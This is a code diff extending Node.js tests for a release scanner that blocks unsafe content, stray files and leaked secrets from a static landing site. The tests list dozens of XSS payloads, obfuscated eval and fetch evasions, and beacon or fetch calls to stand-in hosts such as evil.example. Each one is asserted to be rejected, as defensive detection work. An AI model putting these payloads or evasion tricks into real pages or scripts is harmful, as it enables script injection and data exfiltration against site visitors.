@@ -3,13 +3,13 @@ import { mkdtemp, mkdir, writeFile } from 'node:fs/promises';
 import { tmpdir } from 'node:os';
 import path from 'node:path';
 import test from 'node:test';
-import { checkRelease } from './release-check.mjs';
+import { auditReleaseText, checkRelease } from './release-check.mjs';
 
 test('release check rejects undeclared files and internal markers', async () => {
   const root = await mkdtemp(path.join(tmpdir(), 'landing-release-'));
   await writeFile(path.join(root, 'landing.html'), '<!-- ' + '\x54\x4f\x44\x4f' + ' legal review -->');
   await writeFile(path.join(root, 'backup.zip'), 'x');
-  await assert.rejects(() => checkRelease(root, ['landing.html']), /forbidden content|undeclared file/);
+  await assert.rejects(() => checkRelease(root, ['landing.html']), /forbidden content|undeclared file|forbidden extension/);
 });
 
 test('release check accepts a minimal declared self-hosted site', async () => {
@@ -74,7 +74,7 @@ test('release check rejects archive, backup, and editor suffixes', async () => {
 test('release check rejects bare and triple-slash unknown origins', async () => {
   const root = await mkdtemp(path.join(tmpdir(), 'landing-release-'));
   await writeFile(path.join(root, 'landing.html'), '<a href="//evil/x">Bare</a><a href="///evil.example/x">Triple</a><style>body{background:url(//cdn.example.test/x)}</style>');
-  await assert.rejects(() => checkRelease(root, ['landing.html']), /undeclared external origin|external runtime origin|inline style/);
+  await assert.rejects(() => checkRelease(root, ['landing.html']), /undeclared external (?:origin|navigation)|external runtime origin|inline style/);
 });
 
 test('release check rejects any postMessage call, including template literals', async () => {
@@ -121,7 +121,7 @@ test('release check rejects executable injection and unsafe URL contexts', async
   for (const payload of payloads) {
     const root = await mkdtemp(path.join(tmpdir(), 'landing-release-'));
     await writeFile(path.join(root, 'landing.html'), payload);
-    await assert.rejects(() => checkRelease(root, ['landing.html']), /inline executable|unsafe executable|unsafe URL|unsafe target|inline style, form, or frame/);
+    await assert.rejects(() => checkRelease(root, ['landing.html']), /inline executable|unsafe executable|unsafe URL|unsafe target|inline style|forbidden HTML element/);
   }
 });
 
@@ -140,7 +140,7 @@ test('release check rejects external or downgraded runtime subresources', async 
   ]) {
     const root = await mkdtemp(path.join(tmpdir(), 'landing-release-'));
     await writeFile(path.join(root, 'landing.html'), `<script src="${source}"></script>`);
-    await assert.rejects(() => checkRelease(root, ['landing.html']), /external runtime|undeclared external origin/);
+    await assert.rejects(() => checkRelease(root, ['landing.html']), /external runtime|undeclared external origin|unsafe external navigation/);
   }
 });
 
@@ -163,10 +163,141 @@ test('release check rejects bilingual banned claims and private provenance leaks
 });
 
 test('release check rejects private review trees, masters, and unapproved PNG files', async () => {
-  for (const file of ['private-legal/review.html', 'masters/home-hero.jpg', 'media/home-hero.png']) {
+  for (const file of ['private-legal/review.html', 'private_legal/review.html', 'masters/home-hero.jpg', 'media/home-hero.png']) {
     const root = await mkdtemp(path.join(tmpdir(), 'landing-release-'));
     await mkdir(path.dirname(path.join(root, file)), { recursive: true });
     await writeFile(path.join(root, file), 'safe');
-    await assert.rejects(() => checkRelease(root, [file]), /forbidden private path|forbidden public PNG/);
+    await assert.rejects(() => checkRelease(root, [file]), /forbidden private path|forbidden public PNG|forbidden landing public binary path/i);
   }
+});
+
+test('release check enforces the exact public artifact extension and dotfile allowlist', async () => {
+  for (const file of [
+    '.env', 'secret.env', 'secret.bin', 'hero.tiff', 'hero.bmp', 'hero.psd',
+    'secret.sqlite', 'credentials.yml', 'claims.md', 'backup.sql', 'review.pdf',
+  ]) {
+    const root = await mkdtemp(path.join(tmpdir(), 'landing-release-'));
+    await writeFile(path.join(root, file), 'TOKEN=unsafe-secret-value');
+    await assert.rejects(() => checkRelease(root, [file]), /forbidden (?:extension|landing dotfile)/i);
+  }
+  const root = await mkdtemp(path.join(tmpdir(), 'landing-release-'));
+  await mkdir(path.join(root, '.hidden'));
+  await assert.rejects(() => checkRelease(root, []), /forbidden landing dotfile directory/i);
+});
+
+test('release check rejects arbitrary binary paths despite an allowed extension', async () => {
+  for (const file of ['secret.jpg', 'assets/secret.webp', 'assets/secret.woff2']) {
+    const root = await mkdtemp(path.join(tmpdir(), 'landing-release-'));
+    await mkdir(path.dirname(path.join(root, file)), { recursive: true });
+    await writeFile(path.join(root, file), 'OPENAI_API_KEY=unsafe-value');
+    await assert.rejects(() => checkRelease(root, [file]), /forbidden landing public binary path/i);
+  }
+});
+
+test('release check validates bytes and content hashes at approved binary paths', async () => {
+  const file = 'assets/home-hero-480.deadbeef00.jpg';
+  const root = await mkdtemp(path.join(tmpdir(), 'landing-release-'));
+  await mkdir(path.dirname(path.join(root, file)), { recursive: true });
+  await writeFile(path.join(root, file), 'OPENAI_API_KEY=unsafe-value');
+  await assert.rejects(() => checkRelease(root, [file]), /binary secret|invalid.*image|hash mismatch/i);
+});
+
+test('release scanner normalizes HTML entities, controls, and quoted or unquoted attributes', () => {
+  const payloads = [
+    '<a href=javascript:alert(1)>Open</a>',
+    '<img src=data:image/svg+xml,unsafe>',
+    '<a href=https://app.neryth.com/login target=_blank>Open</a>',
+    '<script src=https://app.neryth.com/app.js></script>',
+    '<a href="java&#x73;cript:alert(1)">Open</a>',
+    '<a href="java\nscript:alert(1)">Open</a>',
+    '<img src="&#104;&#116;&#116;&#112;&#115;&#58;&#47;&#47;evil.example/x">',
+    '<img src="https:\\\\evil.example\\x">',
+    '<img onerror="alert(1)" src=/assets/fallback.jpg>',
+    '<svg onload="alert(1)"></svg>',
+    '<svg><image xlink:href="https://evil.example/x.jpg"></image></svg>',
+    '<p style=color:red>Unsafe</p>',
+    '<button formaction=https://evil.example/>Send</button>',
+    '<video poster=https://evil.example/poster.jpg></video>',
+    '<object data=https://evil.example/file></object>',
+    '<meta http-equiv=refresh content="0;url=https://app.neryth.com/login">',
+    '<script type="module" type="application/ld+json">{"safe":true}</script>',
+    '<img title=">" src=/x onerror=alert(1)>',
+    '<a title=">" href=javascript:alert(1)>Open</a>',
+    '<link rel="canonical stylesheet" href="https://neryth.com/x.css">',
+  ];
+  for (const [index, payload] of payloads.entries()) {
+    assert.throws(() => auditReleaseText(payload, `payload-${index}.html`), /unsafe|external|event|style|network|forbidden|duplicate|inline/i);
+  }
+});
+
+test('release scanner rejects CSS imports, dynamic code APIs, source maps, and console variants', () => {
+  const payloads = [
+    ['unsafe.css', '@import "https://app.neryth.com/x.css";'],
+    ['unsafe.css', 'main{background:url(https:\\2f\\2f evil.example/x.png)}'],
+    ['unsafe.css', 'main{background-image:image-set("https:\\2f\\2f evil.example/x.png" 1x)}'],
+    ['unsafe.js', 'document["createElement"]("script")'],
+    ['unsafe.js', 'document[createElement](script)'],
+    ['unsafe.js', 'node["innerHTML"] = payload'],
+    ['unsafe.js', 'node[innerHTML] = payload'],
+    ['unsafe.js', 'eval?.("unsafe")'],
+    ['unsafe.js', 'import(variable)'],
+    ['unsafe.js', 'fetch("https:" + "/" + "/evil.example")'],
+    ['unsafe.js', 'new XMLHttpRequest()'],
+    ['unsafe.js', 'navigator.sendBeacon("/collect")'],
+    ['unsafe.js', 'new Image().src = "/pixel"'],
+    ['unsafe.js', 'link.href = "https:" + "/" + "/app.neryth.com/x.css"'],
+    ['unsafe.js', 'node.setAttribute("src", "/dynamic.js")'],
+    ['unsafe.js', 'location = "https:" + "/" + "/evil.example"'],
+    ['unsafe.js', 'location.assign(variable)'],
+    ['unsafe.js', 'location.replace(variable)'],
+    ['unsafe.js', 'window.open(variable)'],
+    ['unsafe.js', "globalThis['fe'+'tch']('/collect')"],
+    ['unsafe.js', 'const execute = eval; execute("unsafe")'],
+    ['unsafe.js', "setTimeout('alert(1)', 0)"],
+    ['unsafe.js', "import 'https://neryth.com/x.js'"],
+    ['unsafe.js', 'import "h\\x74tps://evil.example/x.js"'],
+    ['unsafe.js', "document.body.setAttribute('on'+'click', 'alert(1)')"],
+    ['unsafe.js', "Reflect.construct(globalThis['Fun'+'ction'], ['alert(1)'])"],
+    ['unsafe.js', "(()=>{}).constructor('alert(1)')()"],
+    ['unsafe.js', 'node.outerHTML = payload'],
+    ['unsafe.js', 'frame.srcdoc = payload'],
+    ['unsafe.js', "new DOMParser().parseFromString(payload, 'text/html')"],
+    ['unsafe.js', "range.createContextualFragment('<img onerror=alert(1)>')"],
+    ['unsafe.js', 'node.setHTMLUnsafe(payload)'],
+    ['unsafe.js', "navigator.serviceWorker.register('/sw.js')"],
+    ['unsafe.js', 'console["warn"]("debug")'],
+    ['unsafe.js', '/*# sourceMappingURL=unsafe.js.map */'],
+  ];
+  for (const [file, payload] of payloads) {
+    assert.throws(() => auditReleaseText(payload, file), /CSS import|unsafe|external runtime|debug|source-map/i);
+  }
+});
+
+test('release scanner rejects normalized claims, local paths, tokens, and encrypted keys', () => {
+  const payloads = [
+    'Tam çevrim dışı senkronizasyon',
+    'audit-<span>ready</span>',
+    'a&#117;dit-ready',
+    `audit-\u200bready`,
+    'Neryth Yazılım A.&#350;.',
+    '/tmp/neryth/private.txt',
+    '/private/var/folders/secret.txt',
+    'TOKEN=generic-secret-value',
+    'BEGIN ENCRYPTED PRIVATE KEY',
+  ];
+  for (const [index, payload] of payloads.entries()) {
+    assert.throws(() => auditReleaseText(payload, `claim-${index}.html`), /forbidden content/i);
+  }
+});
+
+test('release scanner accepts entity-separated safe rel values', () => {
+  assert.doesNotThrow(() => auditReleaseText(
+    '<a href=https://app.neryth.com/login target=_blank rel="noopener&#32;noreferrer">Open</a>',
+    'safe.html',
+  ));
+});
+
+test('release scanner keeps escaped markup and ordinary identifiers inert', () => {
+  assert.doesNotThrow(() => auditReleaseText('<p>Document literal &lt;script&gt; safely</p>', 'safe.html'));
+  assert.doesNotThrow(() => auditReleaseText('const token = value;', 'safe.js'));
 });
